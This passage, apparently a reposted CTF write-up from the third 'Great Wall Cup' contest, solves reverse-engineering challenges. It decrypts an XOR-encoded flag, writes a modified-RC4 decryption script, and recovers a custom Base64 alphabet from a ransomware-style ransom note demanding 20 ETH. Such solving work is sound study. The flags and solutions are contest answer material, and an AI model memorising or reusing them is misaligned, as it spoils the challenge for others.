+</code></pre>
+<p>00000000: 45 12 14 40 16 10 40 10 0e 47 40 11 15 0e 17 15 &nbsp;E..@[email&#160;protected]@…..
+00000010: 41 12 0e 41 10 14 10 0e 11 40 42 13 13 42 15 42 &nbsp;A..A…[email&#160;protected]
+00000020: 15 14 11 12 &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;….</p>
+<pre><code>连起来：
+</code></pre>
+<p>45121440161040100e474011150e171541120e411014100e114042131342154215141112</p>
+<pre><code>这就是外层代码里的&amp;nbsp;`ll111l11l111`。
+
+1. 4. 识别算法并解密
+
+外层函数已经把算法写出来了：
+</code></pre>
+<p>def&nbsp;l11111l1ll1l(s):
+&nbsp; &nbsp; key =&nbsp;35
+&nbsp; &nbsp; return&nbsp;&#8221;.join(chr(ord(c) ^ key)&nbsp;for&nbsp;c&nbsp;in&nbsp;s)</p>
+<pre><code>也就是单字节 XOR，key 为：
+</code></pre>
+<p>35 = 0x23</p>
+<pre><code>判断条件是：
+</code></pre>
+<p>user_input ^ 0x23 == .1.exe stdout</p>
+<pre><code>所以把 stdout 再 XOR 一次&amp;nbsp;`0x23`&amp;nbsp;就能得到原始输入。
+</code></pre>
+<p>ct =&nbsp;bytes.fromhex(&#8216;45121440161040100e474011150e171541120e411014100e114042131342154215141112&#8217;)
+plain =&nbsp;&#8221;.join(chr(b ^&nbsp;0x23)&nbsp;for&nbsp;b&nbsp;in&nbsp;ct)
+print(plain)
+print(&#8216;flag{&#8216;&nbsp;+ plain +&nbsp;&#8216;}&#8217;)</p>
+<pre><code>输出：
+</code></pre>
+<p>f17c53c3-dc26-46b1-b373-2ca00a6a6721
+flag{f17c53c3-dc26-46b1-b373-2ca00a6a6721}</p>
+<pre><code>### RE-Distorted
+
+1. 1. 整体流程
+
+input → base64 → rc4
+
+base64 为魔改码表，每次不同，无法直接逆向
+rc4 为魔改版本
+
+1. 2. RC4 解密脚本
+</code></pre>
+<p>import base64</p>
+<p>EXE<em>PATH = &#8220;flag.txt.enc&#8221;
+KEY = &#8220;CCB</em>M4gic<em>K3y</em>2026&#8243;
+XOR<em>CONST = 0x37
+OFFSET</em>ADD = 114</p>
+<p>raw<em>ct</em>str = &#8220;cvSfF9JOXb8yx3kwyDSaZGc2cMy6DSpYIeSaP9EQHg96my70D93+DxnmDPq5m97DiuUclA==&#8221;</p>
+<p>raw<em>ct = base64.b64decode(raw</em>ct_str)</p>
+<p>S = list(range(256))
+j = 0
+for i in range(256):
+&nbsp; &nbsp; j = (j + S[i] + ord(KEY[i % len(KEY)])) % 256
+&nbsp; &nbsp; S[i], S[j] = S[j], S[i]</p>
+<p>i, j = 0, 0
+out = bytearray()</p>
+<p>for byte in raw<em>ct:
+&nbsp; &nbsp; i = (i + 1) % 256
+&nbsp; &nbsp; sbox</em>i<em>val = S[i]
+&nbsp; &nbsp; j = (sbox</em>i_val + j) % 256</p>
+<p>&nbsp; &nbsp; S[i], S[j] = S[j], S[i]</p>
+<p>&nbsp; &nbsp; idx = (sbox<em>i</em>val * S[i]) % 256 + OFFSET_ADD
+&nbsp; &nbsp; idx %= 256</p>
+<p>&nbsp; &nbsp; out.append(S[idx] ^ byte ^ XOR_CONST)</p>
+<p>print(f&#8221;[+] Decrypted: {out}&#8221;)</p>
+<pre><code>说明
+OFFSET\_ADD = 114 是关键索引偏移
+
+---
+
+1. 3. 恢复 Base64 码表
+
+思路：使用已知明文（readme）与其密文对照恢复码表
+</code></pre>
+<p>KNOWN<em>PLAINTEXT = &#8220;不好意思，你的文件已经都被我加密了，请支付20ETH到这个地址以解锁你的文件:)\r\n0xCCBA203086038f82380A6A3521ccBf9c56d111eA&#8221;
+CIPHERTEXT &nbsp; &nbsp; &nbsp;= &#8220;eTHfe9m2eZraeZFKccgneTJxeeLzeo9ueTRJeG7gecRatkq2tQQheZHBekLxe9y/eTL/ccgntQy4eorYeTRknMw1VzMOHTSZYeEURQhOETSOEkSURtdZotaoODuUY9SECZWCOZvURcktQsAQnu5SsAPwnM3bnSxJnSn8XMxgnbxNsWXwnb6gnmfMsCkekb6JXSz0nmVw&#8221;
+STD</em>B64 &nbsp; &nbsp; &nbsp; &nbsp; = &#8220;ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/=&#8221;</p>
+<p>import base64</p>
+<p>std<em>enc = base64.b64encode(KNOWN</em>PLAINTEXT.encode()).decode()</p>
+<p>std<em>valid = std</em>enc.rstrip(&#8216;=&#8217;)
+cipher_valid = CIPHERTEXT.rstrip(&#8216;=&#8217;)</p>
+<p>print(f&#8221;std len: {len(std<em>valid)}, cipher len: {len(cipher</em>valid)}&#8221;)
+assert len(std<em>valid) == len(cipher</em>valid)</p>
+<p>charset<em>map = {}
+for s, c in zip(std</em>valid, cipher<em>valid):
+&nbsp; &nbsp; charset</em>map[s] = c</p>
+<p>recovered<em>alphabet = &#8220;&#8221;.join(charset</em>map.get(ch, &#8216;?&#8217;) for ch in STD_B64 if ch != &#8216;=&#8217;)</p>
+<p>print(&#8220;Recovered Alphabet:&#8221;, recovered<em>alphabet)
+print(&#8220;Missing chars:&#8221;, recovered</em>alphabet.count(&#8216;?&#8217;))</p>
+<p>rev<em>map = {c: i for i, c in enumerate(recovered</em>alphabet) if c != &#8216;?&#8217;}
+bits = [rev<em>map[ch] for ch in cipher</em>valid if ch in rev_map]</p>
+<p>out_bytes = bytearray()</p>
+<p>for i in range(0, len(bits), 4):
+&nbsp; &nbsp; v = (bits[i]<<18)|(bits[i+1]<<12)|(bits[i+2]<<6)|bits[i+3]
+&nbsp; &nbsp; out_bytes += bytes([(v>&gt;16)&amp;0xFF, (v&gt;&gt;8)&amp;0xFF, v&amp;0xFF])</p>
+<p>decoded<em>text = out</em>bytes.decode()
+print(&#8220;Decoded:&#8221;, decoded_text)</p>
+<p>match<em>len = min(len(decoded</em>text), len(KNOWN<em>PLAINTEXT))
+print(&#8220;[OK]&#8221; if decoded</em>text[:match<em>len] == KNOWN</em>PLAINTEXT else &#8220;[FAIL]&#8221;)</p>
+<pre><code>输出示例
+
+Recovered Alphabet:
+`3wFSz1/uDPQTnfqasBrW6VmdkX9G?K7vx5HMUOCEZoLh??RYN0gbA?J48etc?2y?`
+
+Missing chars: 6
+
+---
+
+1. 4. 爆破缺失字符
+</code></pre>
+<p>import itertools
+import string</p>
+<p>ALPHABET<em>TEMPLATE = &#8220;3wFSz1/uDPQTnfqasBrW6VmdkX9G?K7vx5HMUOCEZoLh??RYN0gbA?J48etc?2y?&#8221;
+MISSING</em>INDICES = [28, 44, 45, 53, 60, 63]
+MISSING_CHARS = [&#8216;+&#8217;, &#8216;I&#8217;, &#8216;i&#8217;, &#8216;j&#8217;, &#8216;l&#8217;, &#8216;p&#8217;]</p>
+<p>CIPHERTEXT = &#8220;XC05X4+09C8efWIA9E1CqWV+9SBbGJDgkCpiGmoUIungImoMndA=&#8221;</p>
+<p>def decode<em>custom(text, alphabet):
+&nbsp; &nbsp; dec</em>map = {c: i for i, c in enumerate(alphabet)}
+&nbsp; &nbsp; bits = []</p>
+<p>&nbsp; &nbsp; for ch in text.rstrip(&#8216;=&#8217;):
+&nbsp; &nbsp; &nbsp; &nbsp; if ch not in dec<em>map:
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return None
+&nbsp; &nbsp; &nbsp; &nbsp; bits.append(dec</em>map[ch])</p>
+<p>&nbsp; &nbsp; byte<em>data = b&#8221;
+&nbsp; &nbsp; acc = 0
+&nbsp; &nbsp; bit</em>count = 0</p>
+<p>&nbsp; &nbsp; for v in bits:
+&nbsp; &nbsp; &nbsp; &nbsp; acc = (acc << 6) | v
+&nbsp; &nbsp; &nbsp; &nbsp; bit<em>count += 6
+&nbsp; &nbsp; &nbsp; &nbsp; if bit</em>count >= 8:
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; byte<em>data += bytes([(acc >> (bit</em>count &#8211; 8)) &amp; 0xFF])
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; bit_count -= 8</p>
+<p>&nbsp; &nbsp; return byte_data</p>
+<p>for perm in itertools.permutations(MISSING<em>CHARS):
+&nbsp; &nbsp; chars</em>list = list(ALPHABET_TEMPLATE)</p>
+<p>&nbsp; &nbsp; for idx, char in zip(MISSING<em>INDICES, perm):
+&nbsp; &nbsp; &nbsp; &nbsp; chars</em>list[idx] = char</p>
+<p>&nbsp; &nbsp; current<em>alphabet = &#8221;.join(chars</em>list)</p>
+<p>&nbsp; &nbsp; decoded<em>bytes = decode</em>custom(CIPHERTEXT, current<em>alphabet)
+&nbsp; &nbsp; if decoded</em>bytes is None:
+&nbsp; &nbsp; &nbsp; &nbsp; continue</p>
+<p>&nbsp; &nbsp; try:
+&nbsp; &nbsp; &nbsp; &nbsp; text<em>out = decoded</em>bytes.decode(&#8216;ascii&#8217;)</p>
+<p>&nbsp; &nbsp; &nbsp; &nbsp; if all(c in string.printable for c in text<em>out):
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if text</em>out.startswith(&#8220;flag{&#8220;):
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print(&#8220;[MATCH] Alphabet:&#8221;, current_alphabet)</p>
+<p>&nbsp; &nbsp; except UnicodeDecodeError:
+&nbsp; &nbsp; &nbsp; &nbsp; pass</p>
+<pre><code>---
+
+五、最终正确码表
+</code></pre>
+<p>3wFSz1/uDPQTnfqasBrW6VmdkX9GIK7vx5HMUOCEZoLh+iRYN0gbApJ48etcl2yj
+&#8220;`</p>
+<p>验证的方式是通过这个图片是否揭秘成功</p>
+<p><img decoding="async" src="https://mmbiz.qpic.cn/sz_mmbiz_png/L5p13fmOxK23XhSHD6iaKvF3XbUuEs65iaww7aS0FQucHIx5jAjPbQtms0bTiarVZic1nNqNChp7FwFuQFs0gqqMyIvmFQdIfyjfy1XWSlDat8Q/640?wx_fmt=png&from=appmsg&watermark=1" alt="" /></p>
+<hr />
+<p><strong>免责声明：</strong></p>
+<blockquote>
+<p>本文所载程序、技术方法仅面向合法合规的安全研究与教学场景，旨在提升网络安全防护能力，具有明确的技术研究属性。</p>
+<p>任何单位或个人未经授权，将本文内容用于攻击、破坏等非法用途的，由此引发的全部法律责任、民事赔偿及连带责任，均由行为人独立承担，本站不承担任何连带责任。</p>
+<p>本站内容均为技术交流与知识分享目的发布，若存在版权侵权或其他异议，请通过邮件联系处理，具体联系方式可点击页面上方的<strong>联系我</strong>。</p>
+</blockquote>
+<p>本文转载自：Zer0day安全 李七庄驾校
+                    李七庄驾校《第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程》</p>        </div>
+        <div class="turn-small"></div>
+        <div class="sharing-box" data-aos="zoom-in"> 
+          <div class="arrow-share"></div></a> 
+          <div class="triangle-down"></div> </a> 
+
+<span class="favorite-box show-layer" data-show-layer="login-layer"><a class="be-btn-beshare bk no-favorite dah" rel="external nofollow"><span class="like-number sharetip bz">登录收藏</span>
+
+
+
+           <div class="triangle-down"></div></a></span> 
+
+          <div class="arrow-share"></div></a> 
+         <span class="post-link">https://zone.ci//secarticles/wx/529136.html</span> 
+         <a class="tooltip be-btn-beshare be-btn-link be-btn-link-b use-beshare-link-btn bk dah" rel="external nofollow" onclick="myFunction()" onmouseout="outFunc()"><span class="sharetip bz copytip">复制链接</span></a> 
+         <a class="tooltip be-btn-beshare be-btn-link be-btn-link-l use-beshare-link-btn bk dah" rel="external nofollow" onclick="myFunction()" onmouseout="outFunc()"><span class="sharetip bz copytipl">复制链接</span></a> 
+
+          <div class="arrow-share"></div></a>
+        </div>
+      <!--2025-12-16
+        <div class="s-weixin-one bky" data-aos="zoom-in">
+         <div class="weimg-one bky"> 
+          <img src="/zone_ci_images/zone.ci.png" alt="weinxin" />
+          <div class="weixin-h">
+           <strong>版权声明</strong>
+          </div>
+          <div class="weixin-h-w">
+           本站仅做备份收录；仅供研究与教学参考之用，读者将其信息做其他用途，由读者承担全部法律及连带责任，本站不承担任何法律及连带责任。
+          </div>
+         <div class="clear"></div>
+         </div>
+        </div>
+           -->
+<div class="copyright-section bky"> 
+  <div class="logo-container">
+    <img src="/zone_ci_images/copyright.png" alt="weixin" class="copyright-logo">
+  </div>
+  <div class="copyright-text-wrap">
+    <h3 class="copyright-title">版权声明</h3>
+    <p class="copyright-desc">
+      本站仅做备份收录，仅供研究与教学参考之用。<br>读者将信息用于其他用途的，全部法律及连带责任由读者自行承担，本站不承担任何责任。
+    </p>
+  </div>
+  <div class="clear"></div>
+</div>
+          
+        <div class="content-empty"></div>
+        <div class="tg-pc tg-site">
+         <div class="tgb da">
+            <div class="tgb-h">
+                   <a href="//security.zone.ci/" rel="bookmark" target="_blank" title="ZONE.CI 全球网 | 安全领域涉猎者-乌云独行地带">ZONE.CI 全球网 | 安全领域涉猎者-乌云独行地带</a>
+          </div>
+          <!--<textarea cols="1" rows="1" id="qqw-id" class="da" style="position: absolute;top: 0;right: -100;">10010</textarea> 
+             <script type="text/javascript">function copyUrlqqw() {var Urlqqw=document.getElementById("qqw-id");Urlqqw.select();document.execCommand("Copy");alert("QQ号已复制，可粘贴到QQ中添加我为好友！");}</script> 
+             <div class="tgb-q">
+              <a href="https://wpa.qq.com/msgrd?v=3&amp;uin=10010&amp;site=qq&amp;menu=yes" onclick="copyUrlqqw()" target="_blank" rel="external nofollow">ZONE.CI 全球网</a>
+             </div>
+          -->
+          <div class="tgb-c tgb-l"> 
+           <a href="//security.zone.ci/" rel="bookmark" target="_blank" title="ZONE.CI 全球网"><i>ZONE.CI 全球网</i></a>
+          </div>
+          <div class="tgb-c tgb-r"> 
+           <a href="//security.zone.ci/" rel="bookmark" target="_blank" title="安全领域涉猎者-乌云独行地带"></a> 
+           <a href="//security.zone.ci/" rel="bookmark" target="_blank" title="安全领域涉猎者-乌云独行地带"><span class="tgb-t">安全领域涉猎者-乌云独行地带</span><span class="tgb-i"><i class="zm zm-begin"></i></span></a> 
+           <!--<a href="//security.zone.ci/" rel="bookmark" target="_blank" title="ZONE.CI"><span class="tgb-m">.</span></a>-->
+          </div>
+         </div>
+        </div>
+        <footer class="single-footer">
+         <div class="single-cat-tag dah">
+          <div class="single-cat dah">
+           <i class="be be-sort"></i>
+           <a href="/secarticles/wx/" rel="category tag">网络安全文章</a>
+          </div>
+         </div>
+        </footer>
+        <div class="clear"></div>
+       </div>
+      </article>
+      <div class="single-tag">
+       <ul class="be-tags"><li data-aos='zoom-in'><a href='/e/tags/?tagname=java反序列化' title='java反序列化' target='_blank' >java反序列化</a></li> <li data-aos='zoom-in'><a href='/e/tags/?tagname=文件上传' title='文件上传' target='_blank' >文件上传</a></li> <li data-aos='zoom-in'><a href='/e/tags/?tagname=springgatewayrce' title='springgatewayrce' target='_blank' >springgatewayrce</a></li> <li data-aos='zoom-in'><a href='/e/tags/?tagname=二进制逆向' title='二进制逆向' target='_blank' >二进制逆向</a></li> <li data-aos='zoom-in'><a href='/e/tags/?tagname=suid提权' title='suid提权' target='_blank' >suid提权</a></li> <li data-aos='zoom-in'><a href='/e/tags/?tagname=双网卡' title='双网卡' target='_blank' >双网卡</a></li> <li data-aos='zoom-in'><a href='/e/tags/?tagname=目录遍历' title='目录遍历' target='_blank' >目录遍历</a></li> </ul>
+      </div>
+      <div class="slider-rolling-box ms bk" data-aos="fade-in">
+       <div id="slider-rolling" class="owl-carousel be-rolling single-rolling">
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529135.html"><img class="owl-lazy" data-src="/images/random/titlepic/5.jpg" alt="自动化侦察reconFTW" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529135.html" rel="bookmark">自动化侦察reconFTW</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529136.html"><img class="owl-lazy" data-src="/images/random/titlepic/5.jpg" alt="第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529136.html" rel="bookmark">第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529133.html"><img class="owl-lazy" data-src="/images/random/titlepic/8.jpg" alt="数学题库相似题检索系统" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529133.html" rel="bookmark">数学题库相似题检索系统</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529134.html"><img class="owl-lazy" data-src="/images/random/titlepic/5.jpg" alt="AI开发者必备：4款内网穿透工具，让本地大模型服务秒变公网API" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529134.html" rel="bookmark">AI开发者必备：4款内网穿透工具，让本地大模型服务秒变公网API</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529132.html"><img class="owl-lazy" data-src="/images/random/titlepic/9.jpg" alt="（57）风险评估的策划和实施—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529132.html" rel="bookmark">（57）风险评估的策划和实施—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529129.html"><img class="owl-lazy" data-src="/images/random/titlepic/9.jpg" alt="Agent记忆缝合怪fusion-memory" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529129.html" rel="bookmark">Agent记忆缝合怪fusion-memory</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529130.html"><img class="owl-lazy" data-src="/images/random/titlepic/8.jpg" alt="孚盟云CRMBusinessPriceListList.aspxSQL注入漏洞" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529130.html" rel="bookmark">孚盟云CRMBusinessPriceListList.aspxSQL注入漏洞</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529131.html"><img class="owl-lazy" data-src="/images/random/titlepic/9.jpg" alt="RFC813之Deepseek总结版" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529131.html" rel="bookmark">RFC813之Deepseek总结版</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529128.html"><img class="owl-lazy" data-src="/images/random/titlepic/13.jpg" alt="（59）内部审核—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529128.html" rel="bookmark">（59）内部审核—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》</a></h2>
+         <div class="clear"></div>
+        </div>
+        <div id="post-12220" class="scrolling-img post-12220 post type-post status-publish format-standard hentry category-information tag-information snph">
+         <div class="scrolling-thumbnail">
+          <a class="sc" rel="external nofollow" href="/secarticles/wx/529126.html"><img class="owl-lazy" data-src="/images/random/titlepic/5.jpg" alt="社区[bl0ckdev]打造一个人的本地进攻性红队小组agent的碰壁之路[1]" width="280" height="210" /></a>
+         </div>
+         <div class="clear"></div>
+         <h2 class="grid-title over"><a href="/secarticles/wx/529126.html" rel="bookmark">社区[bl0ckdev]打造一个人的本地进攻性红队小组agent的碰壁之路[1]</a></h2>
+         <div class="clear"></div>
+        </div>
+       
+       </div>
+      </div>
+      <nav class="post-nav-img" data-aos="fade-in">
+<div class="nav-img-box post-previous-box ms bk hz">
+<figure class="nav-thumbnail">
+<span class="load"><a class="sc" rel="external nofollow" href="/secarticles/wx/529135.html">
+<img src="/skin/zone_ci/picture/prune.php" data-original="/images/random/titlepic/5.jpg" alt="自动化侦察reconFTW" width="280" height="210" /></a></span>
+</figure> 
+<a href="/secarticles/wx/529135.html">
+<div class="nav-img post-previous-img">
+<div class="post-nav">
+上一篇
+</div>
+<div class="nav-img-t">
+自动化侦察reconFTW</div>
+</div> </a>
+</div>
+
+
+<div class="nav-img-box post-next-box ms bk">
+<figure class="nav-thumbnail">
+<span class="load"><a class="sc" rel="external nofollow" href="">
+<img src="/zone_ci_images/zone.ci.png" data-original="/images/random/titlepic/3.jpg" alt="（53）人工智能目标的确定—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》" width="280" height="210" /></a></span>
+</figure> 
+<a href="">
+<div class="nav-img post-next-img">
+<div class="post-nav">
+下一篇
+</div>
+<div class="nav-img-t">
+（53）人工智能目标的确定—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》</div>
+</div> </a>
+</div>       <div class="clear"></div>
+      </nav>
+      <div class="related-article">
+
+       <article id="post-12220" class="post ms bk doclose" data-aos="fade-in">
+        <figure class="thumbnail"> 
+         <span class="load"><a class="sc" rel="external nofollow" href="/secarticles/wx/529135.html">
+<img src="/images/random/titlepic/5.jpg" data-original="/images/random/titlepic/5.jpg" alt="自动化侦察reconFTW" width="280" height="210" /></a></span> 
+         <span class="cat"><a href="/secarticles/wx/">网络安全文章</a></span>
+        </figure>
+        <header class="entry-header">
+         <h2 class="entry-title"><a href="/secarticles/wx/529135.html" rel="bookmark">自动化侦察reconFTW</a></h2>
+        </header>
+
+
+        <div class="entry-content">
+         <div class="archive-content">
+          文章总结： reconFTW是一款专为渗透测试人员设计的自动化侦察工具，集成子域名枚举、漏洞扫描、开源情报收集等功能，支持分布式扫描和自定义工作流，可有效提升目         </div> 
+         <span class="entry-meta vr"> <span class="date">05-06</span><span class="views"><i class="be be-eye ri"></i>0</span>
+<span class="comment"><a href="#respond"><span class="no-comment"><i class="be be-speechbubble ri"></i>评论</span></a></span> </span> 
+         <span class="title-l"></span>
+        </div>
+        <div class="clear"></div>
+       </article>
+       <article id="post-12220" class="post ms bk doclose" data-aos="fade-in">
+        <figure class="thumbnail"> 
+         <span class="load"><a class="sc" rel="external nofollow" href="/secarticles/wx/529136.html">
+<img src="/images/random/titlepic/5.jpg" data-original="/images/random/titlepic/5.jpg" alt="第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程" width="280" height="210" /></a></span> 
+         <span class="cat"><a href="/secarticles/wx/">网络安全文章</a></span>
+        </figure>
+        <header class="entry-header">
+         <h2 class="entry-title"><a href="/secarticles/wx/529136.html" rel="bookmark">第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程</a></h2>
+        </header>
+
+
+        <div class="entry-content">
+         <div class="archive-content">
+          文章总结： 本文详细记录了第三届’长城杯’网络安全大赛CTF与渗透测试全流程，涵盖从外网渗透到内网横向移动的完整攻击链。关键发现包括通过目录遍历获取数据库凭证、         </div> 
+         <span class="entry-meta vr"> <span class="date">05-06</span><span class="views"><i class="be be-eye ri"></i>0</span>
+<span class="comment"><a href="#respond"><span class="no-comment"><i class="be be-speechbubble ri"></i>评论</span></a></span> </span> 
+         <span class="title-l"></span>
+        </div>
+        <div class="clear"></div>
+       </article>
+       <article id="post-12220" class="post ms bk doclose" data-aos="fade-in">
+        <figure class="thumbnail"> 
+         <span class="load"><a class="sc" rel="external nofollow" href="">
+<img src="/images/random/titlepic/3.jpg" data-original="/images/random/titlepic/3.jpg" alt="（53）人工智能目标的确定—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》" width="280" height="210" /></a></span> 
+         <span class="cat"><a href="/secarticles/wx/">网络安全文章</a></span>
+        </figure>
+        <header class="entry-header">
+         <h2 class="entry-title"><a href="" rel="bookmark">（53）人工智能目标的确定—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》</a></h2>
+        </header>
+
+
+        <div class="entry-content">
+         <div class="archive-content">
+          文章总结： 本文是ISO/IEC42001人工智能管理体系实施指南的一部分，重点阐述了组织在人工智能目标设定上的两个关键层面：组织层面的总目标和部门层面的分解目         </div> 
+         <span class="entry-meta vr"> <span class="date">05-06</span><span class="views"><i class="be be-eye ri"></i>0</span>
+<span class="comment"><a href="#respond"><span class="no-comment"><i class="be be-speechbubble ri"></i>评论</span></a></span> </span> 
+         <span class="title-l"></span>
+        </div>
+        <div class="clear"></div>
+       </article>
+       <article id="post-12220" class="post ms bk doclose" data-aos="fade-in">
+        <figure class="thumbnail"> 
+         <span class="load"><a class="sc" rel="external nofollow" href="/secarticles/wx/529133.html">
+<img src="/images/random/titlepic/8.jpg" data-original="/images/random/titlepic/8.jpg" alt="数学题库相似题检索系统" width="280" height="210" /></a></span> 
+         <span class="cat"><a href="/secarticles/wx/">网络安全文章</a></span>
+        </figure>
+        <header class="entry-header">
+         <h2 class="entry-title"><a href="/secarticles/wx/529133.html" rel="bookmark">数学题库相似题检索系统</a></h2>
+        </header>
+
+
+        <div class="entry-content">
+         <div class="archive-content">
+          文章总结： 本文设计并实现了一个面向大规模数学题库的公式增强型相似题检索系统，通过LaTeX公式规范化、语义向量召回与规则重排的混合检索框架，实现对原题、改写题         </div> 
+         <span class="entry-meta vr"> <span class="date">05-06</span><span class="views"><i class="be be-eye ri"></i>0</span>
+<span class="comment"><a href="#respond"><span class="no-comment"><i class="be be-speechbubble ri"></i>评论</span></a></span> </span> 
+         <span class="title-l"></span>
+        </div>
+        <div class="clear"></div>
+       </article>
+
+
+       <div class="clear"></div>
+      </div>
+      <div class="domargin"></div>
+      <div id="single-widget">
+       <div class="single-wt" data-aos="fade-in">
+        <aside id="related_post-2" class="widget related_post ms bk" data-aos="fade-in">
+         <h3 class="widget-title bkx da"><span class="s-icon"></span><span class="title-i"><span></span><span></span><span></span><span></span></span>相关文章</h3>
+         <div class="post_cat">
+          <ul>           <li class="srm"><a href="" rel="bookmark">（53）人工智能目标的确定—企业信息安全负责人必读系列丛书书稿《ISO/IEC42001:2023人工智能管理体系的标准谬误辨析与实施详解》</a></li>
+                   <li class="srm"><a href="/secarticles/wx/529136.html" rel="bookmark">第三届&#8221;长城杯&#8221;网数智安全大赛CTF&#038;渗透WP全流程</a></li>
+                   <li class="srm"><a href="/secarticles/wx/529135.html" rel="bookmark">自动化侦察reconFTW</a></li>
+                   <li class="srm"><a href="/secarticles/wx/529134.html" rel="bookmark">AI开发者必备：4款内网穿透工具，让本地大模型服务秒变公网API</a></li>
+                   <li class="srm"><a href="/secarticles/wx/529133.html" rel="bookmark">数学题库相似题检索系统</a></li>
+          </ul>
+         </div>
+         <div class="clear"></div>
+        </aside>
+        <aside id="hot_comment-2" class="widget hot_comment ms bk" data-aos="fade-in">
+         <h3 class="widget-title bkx da"><span class="s-icon"></span><span class="title-i"><span></span><span></span><span></span><span></span></span>热评文章</h3>
+         <div id="hot_comment_widget" class="widget-li-icon">
+          <ul>           <li class="srm"><span class="li-icon li-icon-1">1</span><a href="/secarticles/wx/7974.html" rel="bookmark" title=" (2条评论)">实战！一次平平无奇内网渗透记录</a></li>
+                        <li class="srm"><span class="li-icon li-icon-1">2</span><a href="/secarticles/wx/524288.html" rel="bookmark" title=" (0条评论)">PHP代码审计Skill【0day杀手】</a></li>
+                        <li class="srm"><span class="li-icon li-icon-1">3</span><a href="/secarticles/wx/524544.html" rel="bookmark" title=" (0条评论)">行业资讯：某技术学院网络安全开放型区域产教融合实践中心项目，奇安信是赢家</a></li>
+                        <li class="srm"><span class="li-icon li-icon-1">4</span><a href="/secarticles/wx/524800.html" rel="bookmark" title=" (0条评论)">【研究报告】美方对中国南海非对称力量策略解析</a></li>
